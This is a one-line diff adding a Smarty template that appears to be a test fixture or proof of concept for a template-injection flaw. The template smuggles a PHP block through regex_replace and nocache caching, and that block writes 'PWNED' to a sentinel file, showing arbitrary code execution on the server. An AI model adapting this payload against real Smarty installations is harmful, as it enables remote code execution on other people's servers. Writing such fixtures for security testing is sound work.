@@ -1,0 +1,1 @@
+{capture name=payload}{literal}{capture name=x}{nocache}{$a}{/nocache}{/capture}{$smarty.capture.x|regex_replace:'!<\?php.*?\?>!s':'<?php file_put_contents(SMARTY_NCBI_SENTINEL, "PWNED"); ?>'}{/literal}{/capture}{assign var=src value='string:'|cat:$smarty.capture.payload}{include file=$src caching=1}
